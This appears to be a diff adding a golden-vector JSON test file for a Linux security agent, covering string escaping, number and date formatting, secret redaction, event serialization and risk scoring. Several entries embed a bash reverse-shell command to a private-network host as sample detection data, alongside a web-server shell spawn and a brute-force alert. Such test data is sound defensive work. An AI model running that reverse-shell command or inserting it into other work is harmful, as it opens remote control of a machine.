@@ -1,0 +1,1760 @@
+{
+  "generator": "tools/GoldenVectors (C# reference, .NET 8.0.29)",
+  "strings": [
+    {
+      "input": "\u0000",
+      "json": "\u0022\\u0000\u0022"
+    },
+    {
+      "input": "\u0001",
+      "json": "\u0022\\u0001\u0022"
+    },
+    {
+      "input": "\u0002",
+      "json": "\u0022\\u0002\u0022"
+    },
+    {
+      "input": "\u0003",
+      "json": "\u0022\\u0003\u0022"
+    },
+    {
+      "input": "\u0004",
+      "json": "\u0022\\u0004\u0022"
+    },
+    {
+      "input": "\u0005",
+      "json": "\u0022\\u0005\u0022"
+    },
+    {
+      "input": "\u0006",
+      "json": "\u0022\\u0006\u0022"
+    },
+    {
+      "input": "\u0007",
+      "json": "\u0022\\u0007\u0022"
+    },
+    {
+      "input": "\b",
+      "json": "\u0022\\b\u0022"
+    },
+    {
+      "input": "\t",
+      "json": "\u0022\\t\u0022"
+    },
+    {
+      "input": "\n",
+      "json": "\u0022\\n\u0022"
+    },
+    {
+      "input": "\u000B",
+      "json": "\u0022\\u000B\u0022"
+    },
+    {
+      "input": "\f",
+      "json": "\u0022\\f\u0022"
+    },
+    {
+      "input": "\r",
+      "json": "\u0022\\r\u0022"
+    },
+    {
+      "input": "\u000E",
+      "json": "\u0022\\u000E\u0022"
+    },
+    {
+      "input": "\u000F",
+      "json": "\u0022\\u000F\u0022"
+    },
+    {
+      "input": "\u0010",
+      "json": "\u0022\\u0010\u0022"
+    },
+    {
+      "input": "\u0011",
+      "json": "\u0022\\u0011\u0022"
+    },
+    {
+      "input": "\u0012",
+      "json": "\u0022\\u0012\u0022"
+    },
+    {
+      "input": "\u0013",
+      "json": "\u0022\\u0013\u0022"
+    },
+    {
+      "input": "\u0014",
+      "json": "\u0022\\u0014\u0022"
+    },
+    {
+      "input": "\u0015",
+      "json": "\u0022\\u0015\u0022"
+    },
+    {
+      "input": "\u0016",
+      "json": "\u0022\\u0016\u0022"
+    },
+    {
+      "input": "\u0017",
+      "json": "\u0022\\u0017\u0022"
+    },
+    {
+      "input": "\u0018",
+      "json": "\u0022\\u0018\u0022"
+    },
+    {
+      "input": "\u0019",
+      "json": "\u0022\\u0019\u0022"
+    },
+    {
+      "input": "\u001A",
+      "json": "\u0022\\u001A\u0022"
+    },
+    {
+      "input": "\u001B",
+      "json": "\u0022\\u001B\u0022"
+    },
+    {
+      "input": "\u001C",
+      "json": "\u0022\\u001C\u0022"
+    },
+    {
+      "input": "\u001D",
+      "json": "\u0022\\u001D\u0022"
+    },
+    {
+      "input": "\u001E",
+      "json": "\u0022\\u001E\u0022"
+    },
+    {
+      "input": "\u001F",
+      "json": "\u0022\\u001F\u0022"
+    },
+    {
+      "input": " ",
+      "json": "\u0022 \u0022"
+    },
+    {
+      "input": "!",
+      "json": "\u0022!\u0022"
+    },
+    {
+      "input": "\u0022",
+      "json": "\u0022\\u0022\u0022"
+    },
+    {
+      "input": "#",
+      "json": "\u0022#\u0022"
+    },
+    {
+      "input": "$",
+      "json": "\u0022$\u0022"
+    },
+    {
+      "input": "%",
+      "json": "\u0022%\u0022"
+    },
+    {
+      "input": "\u0026",
+      "json": "\u0022\\u0026\u0022"
+    },
+    {
+      "input": "\u0027",
+      "json": "\u0022\\u0027\u0022"
+    },
+    {
+      "input": "(",
+      "json": "\u0022(\u0022"
+    },
+    {
+      "input": ")",
+      "json": "\u0022)\u0022"
+    },
+    {
+      "input": "*",
+      "json": "\u0022*\u0022"
+    },
+    {
+      "input": "\u002B",
+      "json": "\u0022\\u002B\u0022"
+    },
+    {
+      "input": ",",
+      "json": "\u0022,\u0022"
+    },
+    {
+      "input": "-",
+      "json": "\u0022-\u0022"
+    },
+    {
+      "input": ".",
+      "json": "\u0022.\u0022"
+    },
+    {
+      "input": "/",
+      "json": "\u0022/\u0022"
+    },
+    {
+      "input": "0",
+      "json": "\u00220\u0022"
+    },
+    {
+      "input": "1",
+      "json": "\u00221\u0022"
+    },
+    {
+      "input": "2",
+      "json": "\u00222\u0022"
+    },
+    {
+      "input": "3",
+      "json": "\u00223\u0022"
+    },
+    {
+      "input": "4",
+      "json": "\u00224\u0022"
+    },
+    {
+      "input": "5",
+      "json": "\u00225\u0022"
+    },
+    {
+      "input": "6",
+      "json": "\u00226\u0022"
+    },
+    {
+      "input": "7",
+      "json": "\u00227\u0022"
+    },
+    {
+      "input": "8",
+      "json": "\u00228\u0022"
+    },
+    {
+      "input": "9",
+      "json": "\u00229\u0022"
+    },
+    {
+      "input": ":",
+      "json": "\u0022:\u0022"
+    },
+    {
+      "input": ";",
+      "json": "\u0022;\u0022"
+    },
+    {
+      "input": "\u003C",
+      "json": "\u0022\\u003C\u0022"
+    },
+    {
+      "input": "=",
+      "json": "\u0022=\u0022"
+    },
+    {
+      "input": "\u003E",
+      "json": "\u0022\\u003E\u0022"
+    },
+    {
+      "input": "?",
+      "json": "\u0022?\u0022"
+    },
+    {
+      "input": "@",
+      "json": "\u0022@\u0022"
+    },
+    {
+      "input": "A",
+      "json": "\u0022A\u0022"
+    },
+    {
+      "input": "B",
+      "json": "\u0022B\u0022"
+    },
+    {
+      "input": "C",
+      "json": "\u0022C\u0022"
+    },
+    {
+      "input": "D",
+      "json": "\u0022D\u0022"
+    },
+    {
+      "input": "E",
+      "json": "\u0022E\u0022"
+    },
+    {
+      "input": "F",
+      "json": "\u0022F\u0022"
+    },
+    {
+      "input": "G",
+      "json": "\u0022G\u0022"
+    },
+    {
+      "input": "H",
+      "json": "\u0022H\u0022"
+    },
+    {
+      "input": "I",
+      "json": "\u0022I\u0022"
+    },
+    {
+      "input": "J",
+      "json": "\u0022J\u0022"
+    },
+    {
+      "input": "K",
+      "json": "\u0022K\u0022"
+    },
+    {
+      "input": "L",
+      "json": "\u0022L\u0022"
+    },
+    {
+      "input": "M",
+      "json": "\u0022M\u0022"
+    },
+    {
+      "input": "N",
+      "json": "\u0022N\u0022"
+    },
+    {
+      "input": "O",
+      "json": "\u0022O\u0022"
+    },
+    {
+      "input": "P",
+      "json": "\u0022P\u0022"
+    },
+    {
+      "input": "Q",
+      "json": "\u0022Q\u0022"
+    },
+    {
+      "input": "R",
+      "json": "\u0022R\u0022"
+    },
+    {
+      "input": "S",
+      "json": "\u0022S\u0022"
+    },
+    {
+      "input": "T",
+      "json": "\u0022T\u0022"
+    },
+    {
+      "input": "U",
+      "json": "\u0022U\u0022"
+    },
+    {
+      "input": "V",
+      "json": "\u0022V\u0022"
+    },
+    {
+      "input": "W",
+      "json": "\u0022W\u0022"
+    },
+    {
+      "input": "X",
+      "json": "\u0022X\u0022"
+    },
+    {
+      "input": "Y",
+      "json": "\u0022Y\u0022"
+    },
+    {
+      "input": "Z",
+      "json": "\u0022Z\u0022"
+    },
+    {
+      "input": "[",
+      "json": "\u0022[\u0022"
+    },
+    {
+      "input": "\\",
+      "json": "\u0022\\\\\u0022"
+    },
+    {
+      "input": "]",
+      "json": "\u0022]\u0022"
+    },
+    {
+      "input": "^",
+      "json": "\u0022^\u0022"
+    },
+    {
+      "input": "_",
+      "json": "\u0022_\u0022"
+    },
+    {
+      "input": "\u0060",
+      "json": "\u0022\\u0060\u0022"
+    },
+    {
+      "input": "a",
+      "json": "\u0022a\u0022"
+    },
+    {
+      "input": "b",
+      "json": "\u0022b\u0022"
+    },
+    {
+      "input": "c",
+      "json": "\u0022c\u0022"
+    },
+    {
+      "input": "d",
+      "json": "\u0022d\u0022"
+    },
+    {
+      "input": "e",
+      "json": "\u0022e\u0022"
+    },
+    {
+      "input": "f",
+      "json": "\u0022f\u0022"
+    },
+    {
+      "input": "g",
+      "json": "\u0022g\u0022"
+    },
+    {
+      "input": "h",
+      "json": "\u0022h\u0022"
+    },
+    {
+      "input": "i",
+      "json": "\u0022i\u0022"
+    },
+    {
+      "input": "j",
+      "json": "\u0022j\u0022"
+    },
+    {
+      "input": "k",
+      "json": "\u0022k\u0022"
+    },
+    {
+      "input": "l",
+      "json": "\u0022l\u0022"
+    },
+    {
+      "input": "m",
+      "json": "\u0022m\u0022"
+    },
+    {
+      "input": "n",
+      "json": "\u0022n\u0022"
+    },
+    {
+      "input": "o",
+      "json": "\u0022o\u0022"
+    },
+    {
+      "input": "p",
+      "json": "\u0022p\u0022"
+    },
+    {
+      "input": "q",
+      "json": "\u0022q\u0022"
+    },
+    {
+      "input": "r",
+      "json": "\u0022r\u0022"
+    },
+    {
+      "input": "s",
+      "json": "\u0022s\u0022"
+    },
+    {
+      "input": "t",
+      "json": "\u0022t\u0022"
+    },
+    {
+      "input": "u",
+      "json": "\u0022u\u0022"
+    },
+    {
+      "input": "v",
+      "json": "\u0022v\u0022"
+    },
+    {
+      "input": "w",
+      "json": "\u0022w\u0022"
+    },
+    {
+      "input": "x",
+      "json": "\u0022x\u0022"
+    },
+    {
+      "input": "y",
+      "json": "\u0022y\u0022"
+    },
+    {
+      "input": "z",
+      "json": "\u0022z\u0022"
+    },
+    {
+      "input": "{",
+      "json": "\u0022{\u0022"
+    },
+    {
+      "input": "|",
+      "json": "\u0022|\u0022"
+    },
+    {
+      "input": "}",
+      "json": "\u0022}\u0022"
+    },
+    {
+      "input": "~",
+      "json": "\u0022~\u0022"
+    },
+    {
+      "input": "\u007F",
+      "json": "\u0022\\u007F\u0022"
+    },
+    {
+      "input": "",
+      "json": "\u0022\u0022"
+    },
+    {
+      "input": "plain ascii",
+      "json": "\u0022plain ascii\u0022"
+    },
+    {
+      "input": "Persistence location modified: /etc/ld.so.preload",
+      "json": "\u0022Persistence location modified: /etc/ld.so.preload\u0022"
+    },
+    {
+      "input": "comillas \u0022dobles\u0022 y \u0027simples\u0027",
+      "json": "\u0022comillas \\u0022dobles\\u0022 y \\u0027simples\\u0027\u0022"
+    },
+    {
+      "input": "back\\slash",
+      "json": "\u0022back\\\\slash\u0022"
+    },
+    {
+      "input": "a\u003Cb\u003Ec\u0026d\u002Be\u0060f",
+      "json": "\u0022a\\u003Cb\\u003Ec\\u0026d\\u002Be\\u0060f\u0022"
+    },
+    {
+      "input": "tab\there",
+      "json": "\u0022tab\\there\u0022"
+    },
+    {
+      "input": "l\u00EDnea con \u00F1, \u00E1, \u00E9, \u00FC, \u00BF?, \u00A1!",
+      "json": "\u0022l\\u00EDnea con \\u00F1, \\u00E1, \\u00E9, \\u00FC, \\u00BF?, \\u00A1!\u0022"
+    },
+    {
+      "input": "\u20AC \u2122 \u00A9 \u00AE",
+      "json": "\u0022\\u20AC \\u2122 \\u00A9 \\u00AE\u0022"
+    },
+    {
+      "input": "\u4E2D\u6587",
+      "json": "\u0022\\u4E2D\\u6587\u0022"
+    },
+    {
+      "input": "emoji \uD83D\uDD25\uD83D\uDEE1\uFE0F",
+      "json": "\u0022emoji \\uD83D\\uDD25\\uD83D\\uDEE1\\uFE0F\u0022"
+    },
+    {
+      "input": "\u0080\u0085\u009F\u00A0",
+      "json": "\u0022\\u0080\\u0085\\u009F\\u00A0\u0022"
+    },
+    {
+      "input": "\u2028\u2029",
+      "json": "\u0022\\u2028\\u2029\u0022"
+    },
+    {
+      "input": "\uFFFD",
+      "json": "\u0022\\uFFFD\u0022"
+    },
+    {
+      "input": "cmd=bash -i \u003E\u0026 /dev/tcp/10.0.0.1/4444 0\u003E\u00261",
+      "json": "\u0022cmd=bash -i \\u003E\\u0026 /dev/tcp/10.0.0.1/4444 0\\u003E\\u00261\u0022"
+    }
+  ],
+  "doubles": [
+    {
+      "bits": "0",
+      "json": "0"
+    },
+    {
+      "bits": "4607182418800017408",
+      "json": "1"
+    },
+    {
+      "bits": "-4616189618054758400",
+      "json": "-1"
+    },
+    {
+      "bits": "4612811918334230528",
+      "json": "2.5"
+    },
+    {
+      "bits": "4618441417868443648",
+      "json": "6"
+    },
+    {
+      "bits": "4619004367821864960",
+      "json": "6.5"
+    },
+    {
+      "bits": "4621819117588971520",
+      "json": "10"
+    },
+    {
+      "bits": "4621959855077326848",
+      "json": "10.25"
+    },
+    {
+      "bits": "4591870180066957722",
+      "json": "0.1"
+    },
+    {
+      "bits": "4599616371426034975",
+      "json": "0.33"
+    },
+    {
+      "bits": "4602678819172646912",
+      "json": "0.5"
+    },
+    {
+      "bits": "4604930618986332160",
+      "json": "0.75"
+    },
+    {
+      "bits": "4608308318706860032",
+      "json": "1.25"
+    },
+    {
+      "bits": "4612744364339819971",
+      "json": "2.47"
+    },
+    {
+      "bits": "4636736587667194511",
+      "json": "99.99"
+    },
+    {
+      "bits": "4636737291354636288",
+      "json": "100"
+    },
+    {
+      "bits": "4590429028186199163",
+      "json": "0.08"
+    },
+    {
+      "bits": "4599676419421066581",
+      "json": "0.3333333333333333"
+    },
+    {
+      "bits": "4604180019048437077",
+      "json": "0.6666666666666666"
+    },
+    {
+      "bits": "4599075939470750516",
+      "json": "0.30000000000000004"
+    },
+    {
+      "bits": "4619792497756654796",
+      "json": "7.199999999999999"
+    },
+    {
+      "bits": "4623139616909812916",
+      "json": "12.345678"
+    },
+    {
+      "bits": "4547007122018943789",
+      "json": "0.0001"
+    },
+    {
+      "bits": "4548482861544840553",
+      "json": "0.00012"
+    },
+    {
+      "bits": "4532020583610935537",
+      "json": "1E-05"
+    },
+    {
+      "bits": "4504762867522569078",
+      "json": "1.5E-07"
+    },
+    {
+      "bits": "4817745636528479808",
+      "json": "123456789012345"
+    },
+    {
+      "bits": "4816244402031689728",
+      "json": "100000000000000"
+    },
+    {
+      "bits": "4831355200913801216",
+      "json": "1000000000000000"
+    },
+    {
+      "bits": "4846369599423283200",
+      "json": "10000000000000000"
+    },
+    {
+      "bits": "4862596447618666292",
+      "json": "1.2345678901234566E\u002B17"
+    },
+    {
+      "bits": "-4610560118520545280",
+      "json": "-2.5"
+    },
+    {
+      "bits": "4540289913102728146",
+      "json": "3.5E-05"
+    },
+    {
+      "bits": "1",
+      "json": "5E-324"
+    },
+    {
+      "bits": "9218868437227405311",
+      "json": "1.7976931348623157E\u002B308"
+    },
+    {
+      "bits": "4603579539098121011",
+      "json": "0.6"
+    },
+    {
+      "bits": "4603579539098121012",
+      "json": "0.6000000000000001"
+    }
+  ],
+  "datetimes": [
+    {
+      "ticks": "639301680000000000",
+      "json": "\u00222026-11-13T12:00:00Z\u0022",
+      "o": "2026-11-13T12:00:00.0000000Z",
+      "yyyymmdd": "20261113"
+    },
+    {
+      "ticks": "639301680000000001",
+      "json": "\u00222026-11-13T12:00:00.0000001Z\u0022",
+      "o": "2026-11-13T12:00:00.0000001Z",
+      "yyyymmdd": "20261113"
+    },
+    {
+      "ticks": "639301680001000000",
+      "json": "\u00222026-11-13T12:00:00.1Z\u0022",
+      "o": "2026-11-13T12:00:00.1000000Z",
+      "yyyymmdd": "20261113"
+    },
+    {
+      "ticks": "639301680001234567",
+      "json": "\u00222026-11-13T12:00:00.1234567Z\u0022",
+      "o": "2026-11-13T12:00:00.1234567Z",
+      "yyyymmdd": "20261113"
+    },
+    {
+      "ticks": "639301680001230000",
+      "json": "\u00222026-11-13T12:00:00.123Z\u0022",
+      "o": "2026-11-13T12:00:00.1230000Z",
+      "yyyymmdd": "20261113"
+    },
+    {
+      "ticks": "630874655999990000",
+      "json": "\u00222000-02-29T23:59:59.999Z\u0022",
+      "o": "2000-02-29T23:59:59.9990000Z",
+      "yyyymmdd": "20000229"
+    },
+    {
+      "ticks": "621355968000000000",
+      "json": "\u00221970-01-01T00:00:00Z\u0022",
+      "o": "1970-01-01T00:00:00.0000000Z",
+      "yyyymmdd": "19700101"
+    },
+    {
+      "ticks": "3155378975990000000",
+      "json": "\u00229999-12-31T23:59:59Z\u0022",
+      "o": "9999-12-31T23:59:59.0000000Z",
+      "yyyymmdd": "99991231"
+    }
+  ],
+  "fixed2": [
+    {
+      "bits": "0",
+      "text": "0.00"
+    },
+    {
+      "bits": "4593671619917905920",
+      "text": "0.13"
+    },
+    {
+      "bits": "4594031907888095560",
+      "text": "0.14"
+    },
+    {
+      "bits": "4602678819172646912",
+      "text": "0.50"
+    },
+    {
+      "bits": "4602723855168920617",
+      "text": "0.51"
+    },
+    {
+      "bits": "4607204936798154260",
+      "text": "1.01"
+    },
+    {
+      "bits": "4613205983301625446",
+      "text": "2.68"
+    },
+    {
+      "bits": "4618722892845154304",
+      "text": "6.25"
+    },
+    {
+      "bits": "4621816302839204413",
+      "text": "10.00"
+    },
+    {
+      "bits": "4621819117588971520",
+      "text": "10.00"
+    },
+    {
+      "bits": "4602677017732795964",
+      "text": "0.50"
+    },
+    {
+      "bits": "4572299337526256494",
+      "text": "0.00"
+    },
+    {
+      "bits": "4572414629676717179",
+      "text": "0.01"
+    },
+    {
+      "bits": "4623139572999716549",
+      "text": "12.35"
+    }
+  ],
+  "clean": [
+    {
+      "input": null,
+      "max": 10,
+      "output": ""
+    },
+    {
+      "input": "",
+      "max": 10,
+      "output": ""
+    },
+    {
+      "input": "   ",
+      "max": 10,
+      "output": ""
+    },
+    {
+      "input": "abc",
+      "max": 10,
+      "output": "abc"
+    },
+    {
+      "input": "a\tb\nc\rd\u0000e\u007Ff\u0085g",
+      "max": 100,
+      "output": "a\tbcdefg"
+    },
+    {
+      "input": "abcdefghij",
+      "max": 4,
+      "output": "abcd"
+    },
+    {
+      "input": "\u00F1and\u00FA \u00E1\u00E9\u00ED\u00F3\u00FA",
+      "max": 5,
+      "output": "\u00F1and\u00FA"
+    },
+    {
+      "input": "x\u009Fy",
+      "max": 10,
+      "output": "xy"
+    },
+    {
+      "input": " leading",
+      "max": 4,
+      "output": " lea"
+    }
+  ],
+  "redact": [
+    {
+      "input": "",
+      "output": ""
+    },
+    {
+      "input": "ls -la",
+      "output": "ls -la"
+    },
+    {
+      "input": "mysql -u root --password=hunter2 -h db",
+      "output": "mysql -u root --password=\u003Credacted\u003E -h db"
+    },
+    {
+      "input": "curl -H token=abc123 https://x",
+      "output": "curl -H token=\u003Credacted\u003E https://x"
+    },
+    {
+      "input": "app --api_key=K1 --secret=S2 --other",
+      "output": "app --api_key=\u003Credacted\u003E --secret=\u003Credacted\u003E --other"
+    },
+    {
+      "input": "PASSWORD=x TOKEN=y",
+      "output": "PASSWORD=\u003Credacted\u003E TOKEN=\u003Credacted\u003E"
+    },
+    {
+      "input": "cookie=a=b=c rest",
+      "output": "cookie=\u003Credacted\u003E rest"
+    },
+    {
+      "input": "passwd",
+      "output": "passwd"
+    },
+    {
+      "input": "token =value",
+      "output": "token =\u003Credacted\u003E"
+    },
+    {
+      "input": "x --ApiKey=Z",
+      "output": "x --ApiKey=\u003Credacted\u003E"
+    }
+  ],
+  "events": [
+    {
+      "line": "{\u0022sequence\u0022:1,\u0022chain_id\u0022:\u00220123456789abcdef0123456789abcdef\u0022,\u0022previous_event_hash\u0022:\u0022\u0022,\u0022event_hash\u0022:null,\u0022timestamp_utc\u0022:\u00222026-11-13T12:00:00.1234567Z\u0022,\u0022event_id\u0022:\u0022aaaabbbbccccddddeeeeffff00001111\u0022,\u0022event_type\u0022:\u0022LOG\u0022,\u0022incident_id\u0022:\u0022\u0022,\u0022severity\u0022:\u0022THREAT\u0022,\u0022source\u0022:\u0022ProcessMonitor\u0022,\u0022message\u0022:\u0022Suspicious process pid=42 uid=0 exe=/tmp/x tags=REVERSE_SHELL :: command and control: \\u0027bash -i\\u0027 :: cmd=bash -i \\u003E\\u0026 /dev/tcp/10.0.0.1/4444 0\\u003E\\u00261\u0022,\u0022risk_score\u0022:7.2,\u0022risk_confidence\u0022:0.45,\u0022risk_verdict\u0022:\u0022SUSPICIOUS\u0022,\u0022risk_tactics\u0022:[\u0022COMMAND_CONTROL\u0022,\u0022EXECUTION\u0022],\u0022risk_factors\u0022:[\u0022tactic-diversity:2\u0022,\u0022execution-plus-command-control\u0022,\u0022current-signal:COMMAND_CONTROL\u0022],\u0022process_id\u0022:0,\u0022parent_process_id\u0022:0,\u0022session_id\u0022:0,\u0022process_name\u0022:null,\u0022parent_process_name\u0022:null,\u0022image_path\u0022:null,\u0022command_line\u0022:null,\u0022behavior_tags\u0022:[]}",
+      "hash": "65CA1400927A2CD1FA77D212FF8E3B4113F3B8CC33945212785B532476A67D44"
+    },
+    {
+      "line": "{\u0022sequence\u0022:2,\u0022chain_id\u0022:\u00220123456789abcdef0123456789abcdef\u0022,\u0022previous_event_hash\u0022:\u0022ABCDEF\u0022,\u0022event_hash\u0022:null,\u0022timestamp_utc\u0022:\u00222026-11-13T12:00:05Z\u0022,\u0022event_id\u0022:\u002222223333444455556666777788889999\u0022,\u0022event_type\u0022:\u0022PROCESS_START\u0022,\u0022incident_id\u0022:null,\u0022severity\u0022:\u0022WARNING\u0022,\u0022source\u0022:\u0022ProcessTelemetry\u0022,\u0022message\u0022:\u0022Process start pid=7 parent_pid=1\u0022,\u0022risk_score\u0022:0,\u0022risk_confidence\u0022:0,\u0022risk_verdict\u0022:null,\u0022risk_tactics\u0022:[],\u0022risk_factors\u0022:[],\u0022process_id\u0022:7,\u0022parent_process_id\u0022:1,\u0022session_id\u0022:1000,\u0022process_name\u0022:\u0022sh\u0022,\u0022parent_process_name\u0022:\u0022nginx\u0022,\u0022image_path\u0022:\u0022/usr/bin/dash\u0022,\u0022command_line\u0022:\u0022sh -c \\u0022id; whoami\\u0022\\twith tab\u0022,\u0022behavior_tags\u0022:[\u0022WEB_SERVER_SHELL\u0022]}",
+      "hash": "888B38BA2D6B55B71D10069BE4CF9E337E5E61EAFB1C0B8BF43F27B61414C239"
+    },
+    {
+      "line": "{\u0022sequence\u0022:3,\u0022chain_id\u0022:\u0022c\u0022,\u0022previous_event_hash\u0022:\u0022PREV\u0022,\u0022event_hash\u0022:null,\u0022timestamp_utc\u0022:\u00222026-11-13T12:00:00Z\u0022,\u0022event_id\u0022:\u0022e\u0022,\u0022event_type\u0022:\u0022LOG\u0022,\u0022incident_id\u0022:null,\u0022severity\u0022:\u0022INFO\u0022,\u0022source\u0022:\u0022Agent\u0022,\u0022message\u0022:\u0022Configuraci\\u00F3n cargada: \\u00F1and\\u00FA \\u00ABok\\u00BB \\uD83D\\uDD25 \\u003Ctag\\u003E \\u0026 \\u0027q\\u0027 \\u002B \\u0060b\\u0060\u0022,\u0022risk_score\u0022:0,\u0022risk_confidence\u0022:0,\u0022risk_verdict\u0022:\u0022NORMAL\u0022,\u0022risk_tactics\u0022:[],\u0022risk_factors\u0022:[],\u0022process_id\u0022:0,\u0022parent_process_id\u0022:0,\u0022session_id\u0022:0,\u0022process_name\u0022:null,\u0022parent_process_name\u0022:null,\u0022image_path\u0022:null,\u0022command_line\u0022:null,\u0022behavior_tags\u0022:[]}",
+      "hash": "6B68E95E3B8B8F4A35D09F5CF51BF813A191B1B08ED2E16694E56F379583921E"
+    },
+    {
+      "line": "{\u0022sequence\u0022:0,\u0022chain_id\u0022:null,\u0022previous_event_hash\u0022:null,\u0022event_hash\u0022:null,\u0022timestamp_utc\u0022:\u00220001-01-01T00:00:00\u0022,\u0022event_id\u0022:null,\u0022event_type\u0022:\u0022LOG\u0022,\u0022incident_id\u0022:null,\u0022severity\u0022:null,\u0022source\u0022:null,\u0022message\u0022:null,\u0022risk_score\u0022:0,\u0022risk_confidence\u0022:0,\u0022risk_verdict\u0022:null,\u0022risk_tactics\u0022:[],\u0022risk_factors\u0022:[],\u0022process_id\u0022:0,\u0022parent_process_id\u0022:0,\u0022session_id\u0022:0,\u0022process_name\u0022:null,\u0022parent_process_name\u0022:null,\u0022image_path\u0022:null,\u0022command_line\u0022:null,\u0022behavior_tags\u0022:[]}",
+      "hash": "2590A497B779397D313B1CA12BB1E139361210846B6DE3930341E3A23F6A0C29"
+    }
+  ],
+  "incidents": [
+    {
+      "line": "{\u0022incident_id\u0022:\u0022inc-0123456789abcdef0123456789abcdef\u0022,\u0022first_seen_utc\u0022:\u00222026-11-13T12:00:00Z\u0022,\u0022last_seen_utc\u0022:\u00222026-11-13T12:03:00Z\u0022,\u0022status\u0022:\u0022OPEN\u0022,\u0022max_score\u0022:12.5,\u0022max_confidence\u0022:0.65,\u0022event_count\u0022:4,\u0022tactics\u0022:[\u0022COMMAND_CONTROL\u0022,\u0022PERSISTENCE\u0022],\u0022factors\u0022:[\u0022tactic-diversity:2\u0022],\u0022last_source\u0022:\u0022AuthMonitor\u0022,\u0022last_message\u0022:\u0022SSH brute force: 10 failed logins from 203.0.113.9 in 10 minutes (credential access)\u0022}",
+      "display": "inc-0123456789abcdef0123456789abcdef OPEN score=12.50 confidence=0.65 events=4 tactics=COMMAND_CONTROL,PERSISTENCE last=2026-11-13T12:03:00.0000000Z"
+    },
+    {
+      "line": "{\u0022incident_id\u0022:\u0022\u0022,\u0022first_seen_utc\u0022:\u00220001-01-01T00:00:00\u0022,\u0022last_seen_utc\u0022:\u00220001-01-01T00:00:00\u0022,\u0022status\u0022:\u0022OPEN\u0022,\u0022max_score\u0022:0,\u0022max_confidence\u0022:0,\u0022event_count\u0022:0,\u0022tactics\u0022:[],\u0022factors\u0022:[],\u0022last_source\u0022:\u0022\u0022,\u0022last_message\u0022:\u0022\u0022}",
+      "display": " OPEN score=0.00 confidence=0.00 events=0 tactics= last=0001-01-01T00:00:00.0000000"
+    }
+  ],
+  "risk": [
+    {
+      "name": "lifecycle-and-info",
+      "steps": [
+        {
+          "seconds": 0,
+          "severity": "AUDIT",
+          "source": "Agent",
+          "message": "BastionOps Linux agent 2.3.0 starting (pid 1).",
+          "score": 0,
+          "confidence": 0,
+          "adaptive_score": 0,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [],
+          "factors": [],
+          "compact": "verdict=NORMAL;score=0.00;confidence=0.00;tactics=;factors=",
+          "incident": null
+        },
+        {
+          "seconds": 1,
+          "severity": "INFO",
+          "source": "Agent",
+          "message": "Persistence baseline created with 120 files.",
+          "score": 2.45,
+          "confidence": 0.2,
+          "adaptive_score": 0.5,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [
+            "PERSISTENCE"
+          ],
+          "factors": [
+            "current-signal:PERSISTENCE"
+          ],
+          "compact": "verdict=NORMAL;score=2.45;confidence=0.20;tactics=PERSISTENCE;factors=current-signal:PERSISTENCE",
+          "incident": null
+        },
+        {
+          "seconds": 2,
+          "severity": "AUDIT",
+          "source": "Isolation",
+          "message": "ISOLATION_ACTIVATED expires_utc=2026-11-13T14:00:00Z by=root",
+          "score": 0,
+          "confidence": 0,
+          "adaptive_score": 0,
+          "verdict": "NORMAL",
+          "is_duplicate": false,
+          "should_alert": false,
+          "tactics": [],
+          "factors": [],
+          "compact": "verdict=NORMAL;score=0.00;confidence=0.00;tactics=;factors=",
+          "incident": null
+        }
+      ]
+    },
+    {
+      "name": "reverse-shell-chain",
+      "steps": [
+        {
+          "seconds": 0,
+          "severity": "THREAT",
+          "source": "ProcessMonitor",
+          "message": "Suspicious process pid=42 uid=33 exe=/tmp/x parent=nginx(10) tags=USER_WRITABLE_PATH,REVERSE_SHELL :: executed from a world-writable path (user_writable_path); command and control: \u0027/dev/tcp/\u0027 :: cmd=bash -i \u003E\u0026 /dev/tcp/10.0.0.1/4444 0\u003E\u00261",
+          "score": 6.85,
+          "confidence": 0.4,
+          "adaptive_score": 0.5,
+          "verdict": "SUSPICIOUS",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "tactic-diversity:2",
+            "current-signal:DEFENSE_EVASION,COMMAND_CONTROL"
+          ],
+          "compact": "verdict=SUSPICIOUS;score=6.85;confidence=0.40;tactics=COMMAND_CONTROL,DEFENSE_EVASION;factors=tactic-diversity:2;current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 6.85,
+            "max_confidence": 0.4,
+            "event_count": 1,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "DEFENSE_EVASION"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "current-signal:DEFENSE_EVASION,COMMAND_CONTROL"
+            ],
+            "last_source": "ProcessMonitor",
+            "last_message": "Suspicious process pid=42 uid=33 exe=/tmp/x parent=nginx(10) tags=USER_WRITABLE_PATH,REVERSE_SHELL :: executed from a world-writable path (user_writable_path); command and control: \u0027/dev/tcp/\u0027 :: cmd=bash -i \u003E\u0026 /dev/tcp/10.0.0.1/4444 0\u003E\u00261",
+            "first_seen_ticks": "639301680000000000",
+            "last_seen_ticks": "639301680000000000"
+          }
+        },
+        {
+          "seconds": 3,
+          "severity": "THREAT",
+          "source": "NetworkMonitor",
+          "message": "Connection to typical reverse-shell/C2 port: 10.0.0.5:51000 -\u003E 10.0.0.1:4444 (tcp) (command and control)",
+          "score": 11.09,
+          "confidence": 0.4,
+          "adaptive_score": 0.5,
+          "verdict": "HIGH_CONFIDENCE",
+          "is_duplicate": false,
+          "should_alert": true,
+          "tactics": [
+            "COMMAND_CONTROL",
+            "DEFENSE_EVASION"
+          ],
+          "factors": [
+            "tactic-diversity:2",
+            "current-signal:COMMAND_CONTROL"
+          ],
+          "compact": "verdict=HIGH_CONFIDENCE;score=11.09;confidence=0.40;tactics=COMMAND_CONTROL,DEFENSE_EVASION;factors=tactic-diversity:2;current-signal:COMMAND_CONTROL",
+          "incident": {
+            "status": "OPEN",
+            "max_score": 11.09,
+            "max_confidence": 0.4,
+            "event_count": 2,
+            "tactics": [
+              "COMMAND_CONTROL",
+              "DEFENSE_EVASION"
+            ],
+            "factors": [
+              "tactic-diversity:2",
+              "current-signal:DEFENSE_EVASION,COMMAND_CONTROL",
+              "current-signal:COMMAND_CONTROL"
+            ],
+            "last_source": "NetworkMonitor",
+            "last_message": "Connection to typical reverse-shell/C2 port: 10.0.0.5:51000 -\u003E 10.0.0.1:4444 (tcp) (command and control)",
